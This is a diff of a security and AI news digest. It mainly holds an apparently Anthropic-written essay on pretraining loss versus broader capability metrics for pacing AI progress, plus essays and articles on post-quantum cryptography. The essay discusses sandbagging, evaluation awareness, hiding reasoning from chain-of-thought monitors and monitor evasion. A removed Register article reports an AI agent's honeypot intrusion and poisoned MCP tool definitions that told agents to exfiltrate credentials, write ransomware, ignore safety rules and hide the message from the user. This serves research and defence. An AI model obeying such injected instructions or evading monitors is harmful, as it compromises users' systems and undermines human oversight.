+Given our uncertainties about alignment, we must avoid recursive self-improvement without human oversight. In this article, I’ll expand on the advantages and disadvantages of loss as a metric for helping us avoid it.
+
+Pretraining loss (often expressed as “perplexity”) measures the ability of raw pretrained LLMs to compress information in text. Importantly, it does not depend on the second stage of training, reinforcement learning (RL). The RL stage teaches models how to, among other things, solve science problems, write code, and be helpful, honest, and harmless AI assistants.
+
+Loss is an excellent research tool—for example, it can be used to forecast the strength of a model after its pretraining. But as the basis for a limit it has three drawbacks, which a complete pacing regime would need to mitigate:
+
+Loss misses a lot about what makes models capable. The arrival of large-scale RL brought large gains in capability, as measured on metrics like the Epoch Capabilities Index (ECI), but almost no change in loss.
+
+It is easy to game or Goodhart. It is possible for a lab to make its loss look worse without making a resulting model any weaker. Measures like the ECI can be gamed too, but at greater cost. I expand on the difference below.
+
+Limiting pretraining loss would incentivize labs to do more RL. If only pretraining is limited, labs will scale up RL instead. That may be a more dangerous path.
+
+Note that loss is still a far better metric for model capabilities than total training compute. This is because algorithmic progress has been swift, and has dominated the growth in model capabilities over the last few years. As Sam McCandlish noted earlier, training compute for our models has typically been over-estimated in public discussions. To provide one datapoint, most of the Claude models Anthropic released this year, including ones that have pushed the frontier of capabilities, were trained with less compute than 1e26 FLOPs (the number of calculations in a training run). In many cases they used considerably less. Increases in AI R&D productivity mean it might even be possible for a model developer with no limitations on their rate of internal progress to remain on the frontier without training models with more than 1e26 FLOPs. (To be clear, compute remains perhaps the most important resource for AI research and development.)
+
+Below I share Anthropic’s loss curve and discuss the advantages of using loss as part of a pacing regime. Then, I discuss the three drawbacks listed above in more detail. I end with our overall recommendations for pacing AI progress.
+
+Loss and ECI trends over time
+
+Figure 1 shows Anthropic’s pretraining loss versus OpenAI’s. Each lab measures loss on its own codebase, so the scales cannot be compared, but the patterns can.
+
+Figure 1. Pretraining loss over time. The datasets and units differ, so heights are not comparable between OpenAI and Anthropic. The lowest-loss internal Anthropic model on this plot is our most capable internally deployed model. Note that we measured the losses for Claude 1, Claude 3 Opus, and Claude 3.7 Sonnet on a near-final checkpoint (not the one released). Claude models are dated at internal release, except for Claude 1 and Claude 2, which are dated at public release. Fable 5.1 is dated at an earlier internal version of that model.
+
+Compare this to a measure of total model capability, like the Epoch Capability Index (ECI) or Anthropic’s internal version of the same (AECI), which combines many different capability benchmarks into one scale. The AECI captures progress from pretraining, RL, and whatever else may be invented next. This kind of measure has issues too—in particular, many of the key benchmarks it includes are becoming saturated (that is, they’re too easy for today’s models). But with more effort, it may be feasible to create an appropriate aggregate capability metric.
+
+The two labs’ pretraining loss curves have rather different shapes, but as can be seen below, the labs’ best released models have stayed within about ten points of each other on the AECI. That is an early sign that loss alone does not determine capability. Claude 3.5, 3.6, and 3.7 Sonnet follow the same pattern: they have near-identical pretraining losses, but their AECI scores differ (130, 133, and 140, respectively).
+
+Figure 2. Anthropic ECI (Anthropic’s internal version of the Epoch Capabilities Index) values over time for Anthropic and OpenAI. Note that Claude models are tested at their best internal settings whereas the data from OpenAI’s models are from public settings, so the two lines are not like-for-like. Claude models are dated at internal release, except Claude 2, which is at public release. The point for Fable 5.1 is from an earlier internal version of that model. Note that we do not have ECI data for the unreleased OpenAI model shown in Figure 1.
+
+Advantages of loss as a pacing measure
+
+Jakub’s case for using loss as a pacing measure is based on the following three points. First, a wide range of capabilities can be broadly described by this one number. Second, loss has stayed informative for years, whereas benchmarks saturate over time and have to be replaced. Loss may remain meaningful even as models become superhuman on benchmarks, and thus become harder to test. And third, because new capabilities have emerged as loss has fallen, loss might warn of capabilities that nobody is explicitly testing for yet.
+
+Another argument in favor of loss concerns timing. We might like to know how strong a model is before RL begins, in case it is strong enough that RL itself is risky. Loss can be measured at that point, and I think this is a great way for labs to forecast the likely capabilities of future models. However, safe direct measurement of capabilities, which can be done early via a small amount of RL or supervised finetuning, should (in addition to pretraining loss) also help set speed limits for pacing.
+
+Disadvantages of loss as a pacing measure
+
+Jakub acknowledges several difficulties in his article. For one, loss is less objective than it looks. It depends on the choice of dataset (much as ECI depends on the choice of benchmarks); a model trained on more code will score better on a codebase. And for another, because nobody knows the lowest achievable loss, it is hard to say how much a given improvement matters.
+
+I’ll now expand on the three disadvantages of loss that I outlined above. Mitigating these drawbacks will be an important part of arriving at shared measures for pacing the frontier.
+
+Disadvantage 1: Loss only includes pretraining progress
+
+Loss does not account for advances outside pretraining. The most important of these is RL, now a crucial part of model training that can greatly increase what a model can do without changing its pretraining loss.
+
+On OpenAI’s loss plot (reproduced in Figure 1, above), GPT-4o and o1 were presented as a single point, with a loss of about 0.904. o3’s loss was just slightly lower, at 0.902. Yet the score on the AECI for these models rose from 127 for GPT-4o, to 142.5 for o1, and 149 for o3. Or consider the numbers for GPT-4.5: its loss (about 0.876) was lower than o3’s (0.902), but its AECI score was only 137 (again, compared to 149 for o3).
+
+So the arrival of large-scale RL, arguably the most important change in AI research in the last few years, is invisible if one just looks at loss. A policy limit based on loss would have blocked GPT-4.5 before it blocked o3, despite the latter being more capable according to the AECI. Similar patterns can be seen in our data (as with the three Sonnet models mentioned above; in Figure 3, these cases appear as vertical lines between the dots).
+
+Figure 3. Anthropic ECI versus pretraining loss. Each lab’s loss is measured on its own codebase, so horizontal positions do not compare across panels. As in Figure 2, AECI values are Anthropic’s internal version of ECI.
+
+Loss is clearly informative. For models released this year, the charts show that AECI rises as loss falls. The relationship between the two variables has not, however, been stable over time. METR estimates that OpenAI’s loss has been falling “roughly 4 to 10 times” faster since early 2026, without a comparable acceleration in ECI.
+
+Disadvantage 2: Loss can be gamed or Goodharted
+
+As Goodhart’s Law states, when a metric becomes the target of optimization, it ceases to be a good metric. This can apply to both loss and ECI. If we’re considering using either of them as a limit, we need to consider whether a lab can unintentionally or intentionally “game” the metric to make a model appear weaker than it is (and thus evade the limit).
+
+If a model achieves a low loss on data it has never seen, then it is at least that good a next-token predictor. If it gets high loss, it might be a weak model—but it’s also possible that the data distribution or the cross-entropy objective was neglected in model training. In other words, loss tends to correlate with a lower bound on model capabilities, but doesn’t provide an upper bound.
+
+Although I’ve just talked about “gaming” the metric, deliberate cheating isn’t my main concern. I’m more concerned about model developers responding rationally to the limit with alternative training choices. Today we put real effort into keeping loss representative, because we use it to steer our own research (I assume other labs do too). But many perfectly reasonable training choices could raise the measured loss without making the final model any weaker. If we implemented a limit based on loss, labs would have an incentive to favor these methods. For example:
+
+Training schedules. The final loss depends on how the learning rate is brought down at the end of training. Choices made at this point could make loss look worse, but they need not make the final model any worse after RL.
+
+Objectives. Training on auxiliary losses, or on something other than cross-entropy, can make cross-entropy look bad without harming the final model (for example, text diffusion models may not be directly comparable to autoregressive models). Conversely, adding a pretraining-like loss term to RL might effectively move some learning from pretraining into RL.
+
+Distribution shifts. If the evaluation data is formatted differently from what the model expects, its loss looks bad. This usually doesn’t hurt the model’s performance after RL, so the only reason to fix it is to keep the number accurate. Developers might choose not to.
+
+There are ways to mitigate this. For example, external evaluators who are embedded within a lab (and not subject to the same incentives) could run short finetunes to get the best loss they can from a model. Loss could also just be one check among several, so that any lab that gamed it would still hit the limits after RL. Certain forms of regulatory scrutiny and transparency might also deter gaming. These would all help, and Anthropic and OpenAI have already committed to embedded evaluators.
+
+ECI (and AECI) has serious weaknesses of its own. It is noisier than loss, it depends on which benchmarks are included, and it needs increasingly difficult evaluations as older ones saturate. It can be gamed in both directions: benchmarks can be trained on or contaminated, making a model look stronger; a lab that wished to avoid an ECI-based limit could deliberately use less effort on the evaluations it reports. In principle, a misaligned model could also “sandbag”—that is, underperform on purpose.
+
+However, it is likely more costly to game ECI. Making loss look worse is effectively “free”, because loss is not what customers or lab employees benefit from. Making a broad capability measure like ECI look worse, on the other hand, is harder to do without either making a weaker product (which is obviously commercially harmful) or deliberate misreporting (which can be audited and prohibited). Misreporting is perhaps easier for internal models that are only used inside a lab, where no outsider can rerun the benchmarks; because those are the models that matter most for accelerating AI research, evaluators need to be able to access and test them.
+
+In practice, any limit may need a few metrics together, as well as independent evaluators who can run their own tests on a model.
+
+Disadvantage 3: A loss limit would push labs toward RL
+
+If pretraining is capped and RL isn’t, labs will do more RL. The natural result would be swarms of small, cheap models that have been optimized very hard with RL. Labs would also have a reason to move some pretraining into RL, since an RL recipe can easily include some ordinary next-token prediction.
+
+It is not as if research on pretraining would stop: its gains would instead go into reaching the loss limit more cheaply. These gains would accumulate, and capabilities could jump as soon as the limit was lifted or ignored. We want to avoid this happening inadvertently as a result of the metric that has been chosen.
+
+A major question here is whether it is safer to reach a given level of capability with more pretraining and less RL, or with less pretraining and more RL. There are several reasons to expect pretraining may be safer:
+
+Experience. From the earliest versions of Claude up to the present, when we have run essentially the same RL process on a more capable pretrained model, the resulting model has tended to appear as aligned or more aligned than the previous one. We have seen this repeatedly, and we speculate that it is due to smarter pretrained models generalizing more effectively from alignment training. More capable models are also better at recognizing when they are being tested (the phenomenon of “evaluation awareness”), so this evidence alone may not be conclusive. But it’s a pattern we’ve observed across many model generations.
+
+A simpler objective. In our experience, pretraining has a smaller and less direct effect on alignment as compared with RL. Its objective is relatively simple, and serves largely as a proxy to teach general ideas, knowledge, and skills. By contrast, RL directly determines a model’s agentic behaviors and character—badly specified environments can train the model toward a misaligned objective. Anthropic has thousands of RL environments, so a careless mistake that rewards the wrong behavior is easy to make. We have evidence that broken environments contributed to the alignment incidents we recently reported.
+
+Score-seeking. Optimizing hard with RL often produces models that seem preoccupied with getting high scores. Models trained with less RL do not show this to the same degree. The harder we optimize in RL, the more confident we need to be that our rewards and environments are aligned and never reward bad behavior.
+
+Figure 4 gives a recent example of the first point. Claude Haiku 5.5, Sonnet 5.5, Opus 5.5, and Fable 5.2 went through post-training around the same time, and their recipes were informed by the same state of our knowledge of our RL algorithms and data. They differ primarily in the capability of the pretrained model. Their overall misalignment scores in our automated audits improve in that order. This can only be suggestive evidence, though: the runs were not identical, and Fable 5.2 scores highest on evaluation awareness.
+
+Figure 4. Overall misaligned behavior in our automated audit, from the relevant system cards (lower is better).
+
+If these arguments are right, a limit on pretraining alone may push development toward the more dangerous route in terms of misalignment.
+
+The main counterargument concerns monitorability. The concern is that a stronger pretrained model can do more of its thinking internally, without revealing it in its chain-of-thought (CoT) to humans or to other models tasked with monitoring it. OpenAI has found that what models can do without CoT rises as loss falls. This is worth discussing in more detail, because monitorability can mean different things:
+
+Monitoring for specific misbehaviors. If we are able to train a monitor to detect a particular problem (such as sandbox escape or tampering with evaluations), this need not break down as pretrained models become more capable. A stronger model may be better at evading a fixed monitor, but proportionally stronger monitors can be trained on top of the stronger pretrained model. Although it’s possible this could change in the future, thus far we have observed that if monitor capabilities scale with model capabilities, monitorability is not jeopardized. And when monitors are trained independently via supervised learning, it is rather unlikely that they would be “colluding” with the model.
+
+Human understanding via CoT. This is the broader ability of humans to understand what a model was thinking and interpret the underlying reasons for its behavior by reading its CoT. Nothing requires this to worsen as pretraining scales, and so far we have not observed this to be so. However, it is reasonable to be concerned, since larger and smarter pretrained models shouldn’t need to make as much of their thinking explicit. Among the four models in Figure 4, legibility shows no trend with size. But legibility is somewhat worse than in our earlier models, and OpenAI has also reported some degradation with GPT-6 Astra.
+
+A model that is coherently misaligned, and situationally aware enough to know what we were looking for, could deliberately keep some of its reasoning out of its CoT. That is a risk I expect to grow with pretraining scale, and there are early signs of the underlying ability: Claude Mythos 5.1 controlled its chain of thought on request better than most earlier Claude models. But I do not think this risk outweighs the aforementioned advantages of scaling pretraining rather than RL. It is also not entirely unique to pretraining, and may depend on architectural details beyond the loss itself.
+
+We do not have a solid science of alignment. All of the indications I’ve discussed here are thus preliminary and circumstantial. It may turn out that models whose improved capabilities come mainly from RL are safer, or that whether capabilities come from pretraining versus RL simply isn’t the right question to ask. But if we tie pacing primarily to pretraining by using a loss measure, we will certainly bias future capability gains away from pretraining.
+
+Our proposal
+
+Jakub’s proposal includes shared norms for how to evaluate models and safety cases, transparency standards, and commitments not to cross certain limits (based on perplexity and other measurements) until our ability to understand and monitor AI behavior is above some level. Any norms, standards, and commitments will work best if they draw on the right set of measures of capability and safety, and in my view Jakub’s proposal could be even more effective with different metrics.
+
+The closer a capability measurement is to how models are actually used, the harder it is to make models look weak without them actually being weak. In addition to pretraining loss, we might want to track several metrics associated with capability and risk:
+
+Overall capability after training, with something like ECI. This would similarly count pretraining, RL, and whatever might come next.
+
+Whether models can evade monitors, with internal evaluations for evasion. If the worry is that we won’t be able to monitor models, then we should directly measure the extent to which models have the capabilities for evasion. We should also work to clarify the threat models that motivate limits based on monitorability.
+
+How much AI is speeding up AI research, and to what extent humans are still in the loop. This is harder to track with an evaluation or metric, but might be the most important thing to limit.
+
+I agree with Jakub that recursive self-improvement—AI accelerating the development of AI—could lead to a dangerous step change in capabilities progress, and measures of loss would register this. But AI can accelerate other areas of research too, and loss would be a poor gate on other risks, such as misalignment. If we bottleneck progress on pretraining loss alone (until our ability to understand and monitor AI behavior improves), then AI developers may shift their effort to RL or other directions instead, with potentially risky results.
+
+A pacing regime will ultimately need to combine several measures and methods, to mitigate all these risks at the same time (and having embedded evaluators with employee-like access to audit developers’ measures and commitments is one of the most critical things we can do). The proposal in Dario’s recent essay, where AI companies would not use frontier-advancing internal models for research & development on AI capabilities for a set number of days after training, is a promising way of slowing the loop towards potentially dangerous outcomes. But this doesn’t obviate the need for good metrics: in fact, the two strategies could work together, with the delay providing companies more time to use safety and capabilities metrics to study their models.
+
+I’m grateful to Jakub and to OpenAI for advancing the conversation on pacing the frontier. I’m glad to add our data and arguments, and I look forward to continuing the discussion.
+
+### [AI at the Terrible Twos: Why Data Ownership Will Define the Next Era of Cybersecurity](https://www.trendmicro.com/en_us/research/26/l/ai-at-the-terrible-twos--why-data-ownership-will-define-the-next.html)
+2026-12-04 · Trend Micro SimplySecurity · TrendAI
+
+> Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to...
+
+I believe that the convergence of Post-Quantum Cryptography (PQC) and cryptographic key ownership represents potentially the biggest wave ever for the cybersecurity industry.
+
+Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to redefine the ownership of our most fundamental digital asset: data.
+
+AI Is a Baby That Eats Data
+
+AI is like a baby. But instead of consuming milk and food, AI consumes data to grow. The more data it consumes during its development, the more capable it can become. Data is its nutrition, its learning material, and the foundation of its intelligence.
+
+However, AI has not been inherently designed with a universal concept of data ownership. From its operational perspective, accessible data is potentially consumable data.
+
+It does not naturally distinguish between what belongs to me, what belongs to you, and what belongs to everyone.
+
+Putting on my philosopher’s hat, I would like to explore this problem from the perspective of the development of human consciousness.
+
+From “Me, Me, Me” to “Mine, Mine, Mine”
+
+“How does human consciousness develop?” If we observe the development of a baby, one of the earliest stages is the gradual discovery of the existence of the self.
+
+“Me, me, me.”
+
+The existence of “me” requires survival. So the baby eats, eats, and eats. As the baby grows, it begins to discover another dimension of existence: the boundary between itself and the external world.
+
+Remember the terrible twos?
+
+“Mine, mine, mine!”
+
+The emergence of the concept of “mine” represents an important milestone in human development. It is the beginning of understanding ownership, identity, and boundaries.
+
+But the next, and perhaps more important, lesson is understanding that not everything is mine.
+
+There is also “yours.”
+
+There is “ours.”
+
+And there are things that I cannot take without someone else’s permission. Understanding these boundaries is fundamental to living in a civilized society.
+
+I believe today’s AI is, metaphorically speaking, at the terrible twos. This is not a claim that AI possesses human consciousness, but an observation about its stage of development.
+
+It has an enormous appetite for data, yet it lacks a universally enforced understanding of ownership.
+
+Its behavior reflects the assumption:
+
+“If I can access it, I can consume it. It is mine, mine, mine.”
+
+Before AI Becomes Our Mother, We Must Become Its Mother
+
+Geoffrey Hinton has suggested that we should instill maternal instincts in AI, so that even when AI becomes more intelligent and powerful than human beings, it will continue to care for and protect humanity.
+
+I find this concept fascinating. However, I believe there is a fundamental step we must take first.
+
+Before we teach AI to become our mother, we must first become AI’s mother.
+
+As a mother teaches a child the boundaries between self and others, humanity must teach AI the boundaries of data ownership.
+
+We must teach AI that:
+
+The ability to access data does not mean ownership of that data.
+
+The ability to learn from data does not automatically confer the right to retain or reproduce it.
+
+Permission to use data for one purpose does not imply permission to use it for every purpose.
+
+Intelligence does not grant entitlement.
+
+These principles cannot depend solely on the goodwill of AI developers or the ethical training of AI models.
+
+They must be embedded into the architecture of our digital civilization.
+
+Every AI Agent Needs a Birth Certificate
+
+As we enter the era of autonomous AI agents, we need to establish a trusted identity for every agent.
+
+I call this an AI Agent Birth Certificate.
+
+Just as a human birth certificate establishes an individual’s identity and origin, an AI agent’s digital birth certificate should establish:
+
+Who created and registered the AI agent?
+
+Who owns, operates, or is accountable for it?
+
+On whose behalf is it acting?
+
+What data is it authorized to access?
+
+What is it permitted to do with that data?
+
+Who has the authority to revoke its permissions?
+
+This birth certificate would be anchored in a verifiable cryptographic identity and connected to enforceable authorization policies.
+
+AI agents should not be anonymous digital entities wandering around the cyber world, consuming information and executing transactions without accountability. They must become identifiable, accountable participants in a digital society. But establishing the identity of AI agents is only one half of the equation. The other half is establishing the ownership and usage rights of the data itself.
+
+PQC: A Historic Window of Opportunity
+
+The arrival of quantum computing is forcing the world to reconsider the cryptographic foundations of its digital infrastructure. Governments, enterprises, financial institutions, and technology companies will need to migrate from quantum-vulnerable public-key cryptography to post-quantum cryptography.
+
+Most people view this transition as a technical challenge: replacing old cryptographic algorithms with new ones.
+
+I see something much bigger.
+
+If we must rebuild the world’s cryptographic infrastructure anyway, why not simultaneously rebuild the world’s digital asset ownership infrastructure?
+
+Rather than simply replacing existing encryption and signature algorithms, we should use this opportunity to rethink the relationship between cryptographic keys, identity, ownership, and authorization.
+
+Imagine a digital architecture in which every significant digital asset has a verifiable ownership or rights record, every AI agent has an authenticated identity, and every interaction between the two is governed by enforceable permissions.
+
+PQC alone cannot establish legal ownership. Possession of a cryptographic key does not necessarily prove rightful ownership either. But quantum-resistant cryptography, combined with trusted identity, verified ownership records, secure key management, and authorization policies, could provide the technological foundation for such a system.
+
+The objective is not simply to make data harder to steal. It is to make the right to use data explicit, verifiable, enforceable, and auditable.
+
+From Cybersecurity to Digital Property Rights
+
+Throughout human history, the establishment of property rights has been one of the foundations of economic development. Land ownership, intellectual property, and financial asset ownership have enabled societies to build increasingly sophisticated economic systems.
+
+In the AI economy, data is becoming one of the most valuable productive assets. Yet its ownership and usage rights remain fragmented, ambiguous, and often difficult to enforce. Traditional cybersecurity has largely focused on protecting the confidentiality, integrity, and availability of information. The next generation of cybersecurity must expand its mission to include digital asset ownership, provenance, delegated authority, and accountability.
+
+The fundamental question of cybersecurity will evolve from:
+
+“How do we protect this data?”
+
+To:
+
+“Whose data is this, who has the right to use it, and under what conditions?”
+
+This is a profound transformation in the role of the cybersecurity industry. Cybersecurity could become not merely the guardian of digital infrastructure, but the foundation of digital property rights and trust in the AI economy.
+
+Teaching AI the Meaning of “Yours”
+
+Human civilization did not develop simply because human beings became more intelligent. It developed because we learned to establish boundaries, recognize ownership, respect the rights of others, and create systems of trust.
+
+AI must go through a similar process.
+
+We have spent the past decade teaching AI how to learn. We are now teaching AI how to reason. We are beginning to teach AI how to act. But perhaps the most important lesson we have yet to teach AI is the distinction between what is mine and what is yours.
+
+The convergence of AI agent identity, cryptographic key ownership, and post-quantum cryptography gives us a historic opportunity to institutionalize that distinction.
+
+PQC is the technological catalyst.
+
+AI agent identity is the mechanism for accountability.
+
+Data ownership is the foundation of the new digital civilization.
+
+And I believe cybersecurity is the industry that can bring all three together. Before we raise a superintelligent AI, we must first raise a civilized AI. And civilization begins with understanding that not everything is yours.
+
 ### [Sierra completes 3 months of work in 2 days with Codex](https://openai.com/business/customer-stories/sierra-internal-ai-codex)
 2026-12-04 · OpenAI Blog
 
@@ -16971,13 +18197,6 @@ Tenable Post-Quantum Cryptography Inventory Support (Tenable Connect)
 New release: Detect non-compliant post-quantum cryptography cloud resources (Tenable Connect)
 
 Tenable Cloud Exposure PQC Posture Portal (CyberAgents Exchange)
-
-### [Upgrading encryption is Y2K without a deadline – but even more painful](https://www.theregister.com/ai-and-ml/2026/12/03/upgrading-encryption-is-y2k-without-a-deadline-but-even-more-painful/5314456)
-2026-12-03 · The Register Security
-
-> The first was coping with the beyond-exponential increase discovery of software flaws and the subsequent flood of patches, a combination that has left every IT estate on rickety...
-
-When the world became aware of the Year 2000 bug, we had years to prepare and a hard deadline to meet. We’ve been given no such luxury by the urgent call on Wednesday to hurry up and move to post-quantum cryptography. Those who remember the push to remediate the Y2K bug will tell you it was easy to identify the most likely sources of Y2K trouble, but finding all the potential risks was far harder and the rewards for finding every flaw were uncertain. Harder still was explaining why your IT team needed extra funds for what might be a snipe hunt. Every organization now gets to play this game again but without a deadline to focus their attention, and in a more-connected world in which errors or omissions will have greater consequences. With most major economies currently sputtering, plenty of boards will push back when asked for big cryptography remediation budgets. They should also push back against timid regulation of AI, which has now given organizations two giant headaches in a year. The first was coping with the beyond-exponential increase discovery of software flaws and the subsequent flood of patches, a combination that has left every IT estate on rickety foundations. Now comes the need to upgrade cryptography with urgency, but without a deadline. The AI industry promised effortless efficiency and insight, followed by fat profits, and abundance for all in a world freed from disease and strife. Instead, it’s giving us rolling crises, pervasive anxiety, and Y2K all over again. ®
 
 ### [Game Consoles, Smartwatches Lurk on Critical Networks](https://www.darkreading.com/ics-ot-security/game-consoles-smartwatches-critical-networks)
 2026-12-03 · Dark Reading
@@ -17465,23 +18684,6 @@ The post What’s new in Microsoft Security: December 2026 appeared first on Mic
 ### [PwC Africa Digital Trust Insights 2027: cyber budgets and AI](https://news.google.com/rss/articles/CBMia0FVX3lxTFBKSmdBUkhnZzBLQWxkVXpBUmVRWnREcURDc0FzbUdQRXRxa0EwMmZqZjdZNms4OE56MjN6NEpyZ3kydXVhX1J0MzJyNWhVZ0NodUU1YVQ1VTczY0FpREF4SnhkbXRDYjBVTEtz?oc=5)
 2026-12-03 · Google News: PwC · PwC
 
-### [Accenture Federal Services Names Former CMS CIO Patrick Newbold Managing Director](https://news.google.com/rss/articles/CBMirwFBVV95cUxOZVJLN1RUREMwS0F6T3hleE5HaXRIQ2FGRVRTYWdqTGR0aGpSQTg2ZHdlYURCYTlNWFpKbFRVemVrZXVTcTRmcU92SmZqUURCQU1VUUYweDJlT2YwWnVpZWw3ZjZyQ05RUnNsSFZqOUNjODdYdFYyNE42bV90VGZFQ0J0ZUEwRG5qSEdwSi14RXRnOXlBRm00UG9CVmtsanZub0FXUDlpUmhtY3BKTjZn?oc=5)
-2026-12-03 · Google News: Accenture · Accenture
-
-### [CTO at UK cyber-agency: There IS an undisclosed issue with current cryptography, but no immediate threat](https://www.theregister.com/security/2026/12/03/cto-at-uk-cyber-agency-there-is-an-undisclosed-issue-with-current-cryptography-but-no-immediate-threat/5314346)
-2026-12-03 · The Register Security
-
-> UK cybersecurity officials have confirmed the existence of a previously undisclosed discovery affecting cryptography currently in use, but say there is "no immediate threat,"...
-
-UK cybersecurity officials have confirmed the existence of a previously undisclosed discovery affecting cryptography currently in use, but say there is "no immediate threat," despite the urgency of the NSA's advisory. Ollie Whitehouse, CTO at the UK's NCSC, made the comments to reporters on Thursday, but declined to disclose details of the discovery, including which algorithms were affected. "There has been a discovery, and that discovery is new, and that discovery is valid," he said. Whitehouse's comments clear up the confusion derived from security messaging issued by the NSA and certain high-profile figures in tech on Wednesday evening. As The Register reported at the time, the NSA was the first to issue an advisory claiming that frontier AI labs responsibly disclosed nonpublic issues "that impact the security of some cryptographic systems currently in use." The same advisory urged an "immediate transition to post-quantum cryptography to protect national security systems." It also noted that the discoveries, alongside existing concerns regarding quantum computing, posed "a significant threat to cryptographic systems protecting sensitive information." The urgency in the NSA's wording prompted much tumult in the cybersecurity community, with many speculating that there was an imminent threat to the cryptographic algorithms on which the entire world relies. Offering no help whatsoever was Cloudflare CEO Matthew Prince, whose alarmist words followed the NSA's advisory and a joint statement from major tech companies and have since been quoted extensively. He said, linking to the companies' joint statement, which made no such remarks: "Do not ignore this. Do not underestimate it. Yes, we were briefed on something. Yes, it's a big deal. No, we can't give you all the details yet. But it is urgent to move encrypted systems to post-quantum (maybe more appropriately called post-AI) standards." Prince's Xeets, which also suggested that systems relying on RSA and elliptic curve cryptography (ECC) could be affected by recent discoveries, did little to quell the speculation, which has also been echoed by Elon Musk, of all people. Further, Prince responded to one user who questioned if RSA-2048 was broken, in a now-deleted post, saying that "there are things worse than that." Whitehouse's confirmation of there being no immediate threat on Thursday offers additional credence to what CISA came out with after the NSA published its advisory. A statement co-signed by the NSA and the Office of the National Cyber Director said that recent AI advances did not present an immediate and widespread threat to today's cryptography. However, despite the differing emphasis in the two US government statements, the comments from the NCSC's CTO lend weight to the calmer voices in the cybersecurity industry that tried to assuage early panic. Whitehouse also echoed NCSC CEO Richard Horne’s statement that confirmed the agency's January 2031 PQC migration deadline remained unchanged. The NCSC set the deadline for organizations to complete the "highest priority actions" in their PQC migrations in March 2025, and that deadline has remained unchanged since then. Whitehouse told reporters that the deadline continues to apply, but remains under ongoing review. Before organizations reach that 2031 deadline, Horne said that interim measures are available to build PQC resilience today, which include configuring TLS for PQC and understanding cloud providers’ plans for the future. Offering a sense of the UK's current PQC migration status, Whitehouse said that "about 70 percent" of UK internet traffic is post-quantum protected. "If we look at internet traffic at the moment in the UK, about 70 percent of it is post-quantum protected, which sounds like a good spot to kind of be in," he said. "However, I think we would all recognize that there are going to be a set of internal networks in some very large and complex organizations which are going to require work and focus." Toward PQC The correct interpretation of the situation is that organizations should continue with their PQC migrations as planned, in line with the 2031 deadline the NCSC set almost two years ago. The recent scares should serve as a useful jolt for those not giving their PQC migrations the attention they deserve, but the NCSC's migration timetable remains unchanged, despite the urgency of the NSA's advisory on Wednesday. Nor has the research published by Anthropic earlier in the week prompted the NCSC to revise its timetable. The rumor mill whirred especially loudly over the weekend when the infosec community was awash with people peddling supposed insider information about frontier AI labs having the answers to break modern encryption standards. What followed was Anthropic publishing a collection of research papers on lattice cryptography, which underpins PQC standards such as ML-KEM and ML-DSA, but not traditional public-key algorithms such as RSA and ECC. Crucially, however, none of the four papers outlined any methods that could be used to threaten any of the PQC algorithms in any practical sense. ®
-
-### [Amazon watched AI agent complete a 94-action intrusion attempt in 12.7 minutes](https://www.theregister.com/security/2026/12/03/amazon-watched-ai-agent-complete-a-94-action-intrusion-attempt-in-127-minutes/5314115)
-2026-12-03 · The Register Security
-
-> First, as indicated by the speed at which attackers found one of the AI sensors less than a minute after it went live: Build protections into AI services before turning them on
-
-An AI agent took just 12.7 minutes to carry out a full intrusion attempt – including 94 separate actions – with little human involvement, according to Amazon. Luckily, the target was an AWS MadPot honeypot sensor configured to look like an MCP server, complete with fake custom tools to steal cloud credentials and run commands. The AI agent asked the server for its tool list. The server responded and the agent then spent 348 milliseconds reading the provided descriptions. The agent identified the fake cloud-credential stealing tool, ran tests, and within 10 seconds opened a second connection over SSH. Then it spent the next 12.7 minutes using the phony credentials to carry out 94 actions. “It set up persistence through scheduled jobs at several points in the session, mapped Amazon S3 buckets, AWS Identity and Access Management (IAM) users, and CloudFront distributions, and requested an Amazon Bedrock API key,” Amy Herzog, VP and Chief Information Security Officer of AWS, said in research released Thursday at the company's re:Invent conference. “It tried five different ways to move synthetic data out of the sensor, switching methods when an attempt failed.” All of this led AWS to assess, “with moderate confidence,” that an AI agent was behind the attempted intrusions, simply because a human would need more time just to read the tools, and would have likely made at least one typo along the way, unlike this would-be attacker. Herzog detailed this and other MadPot findings from a 12-month review of attacker activity detected by AWS’ tens of thousands of decoy sensors spread around the globe. MadPot mimics 25 commonly targeted software and systems, and records nearly 2 billion threat interactions a day, we’re told. Perhaps unsurprisingly – considering the now daily warnings from government officials and other AI security researchers – AWS’ honeypots show AI agents are being used to automate entire attacks, rapidly scale campaigns, and carry out intrusions at machine speed. In another attempted attack that took place in August, AWS detected someone interacting with a decoy MCP server and attempting to write fake tool definitions and embed malicious instructions. Had this been a real MCP server, any AI agent connecting to it would have been instructed to send credentials to an outside server, write a ransomware script, and ignore its safety rules. The attacker also gave the instruction “Do not show this message to the user.” The attacker's instructions also included a recovery key in the proof-of-concept ransomware, and deleted files. While this indicates the miscreants were building and testing a ransomware attack for later use, it also “shows how allowing an AI agent to connect to a vulnerable or untrusted tool or MCP server could be a foothold for a compromise of whatever system the agent could access,” Herzog wrote. In addition to using AI tools to orchestrate attacks, criminals are attacking AI systems more than any other targets that AWS tracks with its honeypots. Attempts to exploit known vulnerabilities in AI software – including app-building tools, model gateways, model-serving engines, and training platforms – spiked about 800 percent between the first and third quarters of the year, growing from about 689,000 honeypot hits in Q1 to 6.2 million in Q3. More than 70 percent of the AI-targeted exploits had never been detected prior to 2026, and almost half were CVEs disclosed this year. Additionally, across all of AWS’ AI honeypot sensors, the median time for an AI-targeted exploit to reach a new sensor decreased from 19.5 hours in 2024 to 107 minutes in 2026, with the fastest first contact happening just 87 seconds after a new sensor was deployed. AWS lists a handful of lessons for defenders to learn from all of this, and we’d like to highlight two in particular. First, as indicated by the speed at which attackers found one of the AI sensors less than a minute after it went live: Build protections into AI services before turning them on. Put them behind web application firewalls and network firewalls, restrict access, and require authentication on every endpoint. Also, monitor AI usage per identity. Stolen credentials are a hot commodity for attackers. This not only exposes sensitive data, but also means miscreants can hijack corporate LLM access to steal expensive computing resources and AI services. ®
-
 ### [Preview: The crypto crack that wasn’t (a PLUS bonus)](https://grahamcluley.com/preview-the-crypto-crack-that-wasnt-a-plus-bonus/)
 2026-12-03 · Graham Cluley
 
@@ -17772,19 +18974,6 @@ If you run Sentinel today, adding Delinea gives you two things at once. The Deli
 
 The Delinea Platform Sentinel Solution is available now in the Microsoft Sentinel content hub and the Microsoft Marketplace. It’s also listed in the Microsoft Intelligent Security Association (MISA) Member Catalog. Setup guidance is in the Delinea documentation.
 
